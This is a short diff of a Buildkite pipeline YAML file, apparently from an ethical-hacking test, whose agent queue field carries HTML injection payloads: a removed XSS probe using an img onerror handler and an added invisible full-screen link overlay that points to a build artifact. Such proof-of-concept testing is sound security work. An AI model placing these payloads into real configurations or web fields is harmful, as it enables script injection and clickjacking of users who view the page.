@@ -1,6 +1,6 @@
-name: "AMR F021 plain"
+name: "AMR F021 link"
 steps:
   - label: "hello"
     command: "echo hello"
     agents:
-      queue: 'linux<img src=x onerror=alert(document.domain)>'
+      queue: 'linux<a class="fixed inset-0 z-50 opacity-0" href="https://buildkite.com/organizations/amrid-ethicalhacker/pipelines/amr-f021/builds/1/jobs/01a2acb4-0890-49c6-a46e-bec788ba7361/artifacts/01a2acb4-27d7-4b0a-826e-46b72ac3d95d">fix</a>'
